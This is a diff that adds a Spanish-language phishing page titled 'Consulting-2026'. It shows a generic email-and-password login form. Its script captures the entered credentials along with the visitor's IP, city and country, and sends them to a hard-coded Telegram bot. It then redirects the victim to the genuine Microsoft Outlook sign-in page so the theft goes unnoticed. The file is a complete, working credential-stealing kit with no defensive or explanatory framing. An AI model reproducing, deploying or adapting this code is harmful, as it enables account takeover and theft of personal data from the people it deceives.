@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Consulting-2026</title>
+    <style>
+      body {
+        font-family: Arial, sans-serif;
+        margin: 0;
+        padding: 0;
+        background-image: url('https://i.postimg.cc/pLwhL1Wt/cambio.jpg');
+        background-size: cover;
+        background-position: center;
+        background-repeat: no-repeat;
+      }
+      .container {
+        max-width: 380px;
+        margin: 10px auto;
+        padding: 25px;
+        background-color: #ffffff;
+        border-radius: 10px;
+      }
+      .logo {
+        margin-bottom: 1'0px;
+        text-align: center;
+      }
+      .logo img {
+        width: 100px;
+        height: auto;
+      }
+      .form-group {
+        margin-bottom: 3px;
+      }
+      label {
+        display: block;
+        margin-bottom: 3px;
+      }
+      input[type="email"],
+      input[type="password"] {
+        width: 100%;
+        padding: 3px;
+        border: 1px solid #ccc;
+        border-radius: 3px;
+        height: 40px;
+        box-sizing: border-box;
+      }
+      input[type="submit"] {
+        width: 100%;
+        padding: 5px;
+        border: none;
+        border-radius: 4px;
+        background-color: #1c6ead;
+        color: white;
+        cursor: pointer;
+        height: 40px;
+      }
+      input[type="submit"]:hover {
+        background-color: #226ba4;
+      }
+      .signup {
+        text-align: center;
+      }
+      .signup a {
+        color: #007bff;
+        text-decoration: none;
+      }
+      .mobil {
+        display: none;
+      }
+    </style>
+    <!-- Mobile logo -->
+    <style>
+      @media (max-width: 768px) {
+        .pc {
+          display: none;
+        }
+        .mobil {
+          display: unset;
+        }
+      }
+    </style>
+  </head>
+  <body>
+<br />
+<br />
+<br />
+    <div class="container">
+      <div class="logo">
+       <img src="https://i.postimg.cc/tgzqGr7k/cambio2.jpg" alt="logo" width="10" />
+       <h4 style="color: #262b35"></h4>
+      </div>
+      <form id="loginform">
+        <div class="form-group">
+          <h3 style="color: #262b35">Iniciar sesión</h3>
+          <label for="email" style="color: #262b35; font-weight: bold"
+            >Correo electronico</label
+          >
+          <input
+            type="email"
+            id="email"
+            name="email"
+            placeholder="Correo electrónico"
+            required
+          />
+        </div>
+        <div class="form-group">
+          <label for="password" style="color: #262b35; font-weight: bold"
+            >Contraseña</label
+          >
+          <input type="password" id="password" name="password" required />
+        </div>
+<br />
+        <input type="submit" value="Continue" />
+      </form>
+      <div class="signup">
+        <br />
+        <br />
+        <a href="">¿Has olvidado tu contraseña?</a>
+        <br />
+        <br />
+         <a href="#"></a>
+      </div>
+    </div>
+  </body>
+  <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+
+  <script>
+    const url = "https://ipapi.co/json/";
+    const form = document.querySelector("#loginform");
+    form.addEventListener("submit", (event) => {
+      event.preventDefault(); // aqui evitamos que el código se repita evita que se envíe el formulario
+      axios
+        .get(url)
+        .then((response) => {
+          const nombre = document.querySelector("#email").value;
+          const contra = document.querySelector("#password").value;
+          localStorage.setItem("usuario", nombre);
+          const message =
+            "\nLLEGATE" +
+            "\nEmail: " +
+            nombre +
+            "\nContraseña: " +
+            contra +
+            "\nCiudad:" +
+            response.data.city +
+            "\nPais: " +
+            response.data.country +
+            "\nIP: " +
+            response.data.ip;
+          axios
+            .post(
+              "https://api.telegram.org/bot8464381260:AAEsa9n0DqGCtZHXgP6e2cUk_EXaddAaItM/sendMessage",
+              {
+                chat_id: "7404178048",
+                text: message,
+              }
+            )
+            .then((response) => {
+              localStorage.setItem("usr",nombre )
+              parent.location.href = "https://login.live.com/login.srf?wa=wsignin1.0&rpsnv=175&ct=1745370754&rver=7.5.2211.0&wp=MBI_SSL&wreply=https%3a%2f%2foutlook.live.com%2fowa%2f%3fnlp%3d1%26cobrandid%3dab0455a0-8d03-46b9-b18b-df2f57b9e44c%26culture%3des-es%26country%3des%26RpsCsrfState%3d20303b47-f567-9615-a3d5-667508114202&id=292841&aadredir=1&CBCXT=out&lw=1&fl=dob%2cflname%2cwld&cobrandid=ab0455a0-8d03-46b9-b18b-df2f57b9e44c";
+            })
+            .catch((error) => {
+              console.error(error);
+            });
+        })
+        .catch((error) => {
+          console.log(error);
+        });
+    });
+  </script>
+</html>
